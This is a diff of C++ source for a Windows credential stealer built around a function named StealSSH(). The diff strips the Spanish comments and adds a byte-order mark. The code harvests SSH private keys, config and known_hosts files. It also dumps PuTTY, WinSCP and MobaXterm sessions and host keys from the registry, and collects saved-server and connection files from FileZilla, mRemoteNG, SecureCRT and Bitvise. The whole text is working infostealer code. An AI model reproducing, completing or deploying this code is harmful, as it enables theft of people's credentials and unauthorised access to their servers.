@@ -1,4 +1,4 @@
-#include "ssh.h"
+﻿#include "ssh.h"
 #include "../utils/str.h"
 #include <windows.h>
 #include <filesystem>
@@ -94,7 +94,7 @@ void AddFile(Ctx& c, const std::string& full, const std::string& rel) {
     AddBuf(c, rel, (const uint8_t*)buf.data(), buf.size(), IsKeyName(fnLow));
 }
 
-// ---- Registro ----
+
 
 std::string RegValToStr(DWORD type, const BYTE* data, DWORD cb) {
     if (type == REG_SZ || type == REG_EXPAND_SZ) {
@@ -106,7 +106,7 @@ std::string RegValToStr(DWORD type, const BYTE* data, DWORD cb) {
         DWORD v = *(const DWORD*)data;
         return std::to_string(v);
     }
-    // binario: hex truncado
+
     std::string o;
     DWORD n = (std::min)(cb, (DWORD)256);
     char hb[4];
@@ -118,8 +118,8 @@ std::string RegValToStr(DWORD type, const BYTE* data, DWORD cb) {
     return o;
 }
 
-// Vuelca valores de una clave abierta a "Nombre=valor\n". Devuelve nº de valores.
-// Si wantHost/user, captura HostName/UserName para el preview.
+
+
 int DumpKeyValues(HKEY h, std::string& out, Ctx& c, bool grabHosts) {
     DWORD nvals = 0;
     DWORD maxN = 0, maxD = 0;
@@ -137,7 +137,7 @@ int DumpKeyValues(HKEY h, std::string& out, Ctx& c, bool grabHosts) {
             continue;
         std::string name = WideToUtf8(std::wstring(nb.data(), nn));
         std::string val = RegValToStr(tp, db.data(), dd);
-        // recortar valores gigantes (certs/keys embebidos)
+
         if (val.size() > 2048) val.resize(2048);
         out += "  " + name + "=" + val + "\n";
         if (grabHosts) {
@@ -152,10 +152,10 @@ void DumpSessionsTree(HKEY root, const wchar_t* sub, const std::string& rel,
                       Ctx& c, bool grabHosts, int maxSubs) {
     HKEY h = nullptr;
     if (RegOpenKeyExW(root, sub, 0, KEY_READ, &h) != ERROR_SUCCESS) return;
-    // valores propios (p.ej. SshHostKeys: nombre=key)
+
     std::string txt;
     DumpKeyValues(h, txt, c, grabHosts);
-    // subclaves = sesiones
+
     wchar_t sn[256];
     int nsub = 0;
     for (DWORD i = 0;; i++) {
@@ -178,7 +178,7 @@ void DumpSessionsTree(HKEY root, const wchar_t* sub, const std::string& rel,
     if (!txt.empty()) AddText(c, rel, txt);
 }
 
-// ---- Parsers para preview de hosts ----
+
 
 void ParseSshConfig(Ctx& c, const std::string& text) {
     size_t i = 0;
@@ -193,7 +193,7 @@ void ParseSshConfig(Ctx& c, const std::string& text) {
         std::string key = LowerS(TrimS(ln.substr(0, sp)));
         std::string val = TrimS(ln.substr(sp + 1));
         while (!val.empty() && val.front() == '=') val = TrimS(val.substr(1));
-        // "HostName xxx" / "Host xxx" / "Hostname=xxx"
+
         if (key == "hostname") {
             size_t s = val.find_first_of(" \t");
             AddHost(c, s == std::string::npos ? val : val.substr(0, s));
@@ -211,14 +211,14 @@ void ParseKnownHosts(Ctx& c, const std::string& text) {
         if (ln.empty() || ln[0] == '#' || ln[0] == '@') continue;
         size_t sp = ln.find_first_of(" \t");
         std::string first = sp == std::string::npos ? ln : ln.substr(0, sp);
-        if (first.find('|') != std::string::npos) continue;  // hashed
+        if (first.find('|') != std::string::npos) continue;
         size_t k = 0;
         while (k < first.size()) {
             size_t kk = first.find(',', k);
             std::string h = first.substr(k, kk == std::string::npos
                                                ? std::string::npos
                                                : kk - k);
-            // quitar :puerto
+
             size_t col = h.rfind(':');
             size_t brk = h.rfind(']');
             if (col != std::string::npos && (brk == std::string::npos || col > brk)) {
@@ -250,7 +250,7 @@ void ParseFileZillaHosts(Ctx& c, const std::string& text) {
     }
 }
 
-}  // namespace
+}
 
 SshOut StealSSH() {
     SshOut o;
@@ -261,7 +261,7 @@ SshOut StealSSH() {
     std::string appdata = EnvW(L"APPDATA");
     std::string localapp = EnvW(L"LOCALAPPDATA");
 
-    // 1. OpenSSH: %USERPROFILE%\.ssh\ (no recursivo)
+
     if (!home.empty()) {
         std::string d = home + "\\.ssh";
         std::error_code ec;
@@ -279,7 +279,7 @@ SshOut StealSSH() {
                              EndsWith(fl, ".pub") || IsKeyName(fl));
                 if (!want) continue;
                 std::string full = it->path().string();
-                // preview antes de mover (necesitamos el texto)
+
                 if (fl == "config" || fl == "known_hosts") {
                     std::ifstream f(full, std::ios::binary);
                     if (f) {
@@ -295,7 +295,7 @@ SshOut StealSSH() {
         }
     }
 
-    // 2. PuTTY (registro)
+
     DumpSessionsTree(HKEY_CURRENT_USER,
                      L"Software\\SimonTatham\\PuTTY\\Sessions",
                      "SSH\\PuTTY\\Sessions.txt", c, true, 64);
@@ -303,7 +303,7 @@ SshOut StealSSH() {
                      L"Software\\SimonTatham\\PuTTY\\SshHostKeys",
                      "SSH\\PuTTY\\SshHostKeys.txt", c, false, 0);
 
-    // 3. WinSCP (registro + ini portable)
+
     DumpSessionsTree(HKEY_CURRENT_USER,
                      L"Software\\Martin Prikryl\\WinSCP 2\\Sessions",
                      "SSH\\WinSCP\\Sessions.txt", c, true, 64);
@@ -318,7 +318,7 @@ SshOut StealSSH() {
         }
     }
 
-    // 4. FileZilla
+
     if (!appdata.empty()) {
         std::string fz = appdata + "\\FileZilla\\";
         const char* fns[] = {"sitemanager.xml", "recentservers.xml",
@@ -337,14 +337,14 @@ SshOut StealSSH() {
         }
     }
 
-    // 5. MobaXterm (ini + registro, passwords cifrados -> crudo)
+
     if (!home.empty())
         AddFile(c, home + "\\Documents\\MobaXterm\\MobaXterm.ini",
                 "SSH\\MobaXterm\\MobaXterm.ini");
     DumpSessionsTree(HKEY_CURRENT_USER, L"Software\\Mobatek\\MobaXterm",
                      "SSH\\MobaXterm\\Registry.txt", c, false, 64);
 
-    // 6. mRemoteNG / SecureCRT / Bitvise
+
     if (!appdata.empty()) {
         AddFile(c, appdata + "\\mRemoteNG\\confCons.xml",
                 "SSH\\mRemoteNG\\confCons.xml");
@@ -384,7 +384,7 @@ SshOut StealSSH() {
         }
     }
 
-    // 7. Barrido de claves sueltas (solo nivel superior, no recursivo)
+
     {
         std::vector<std::string> dirs;
         if (!home.empty()) {
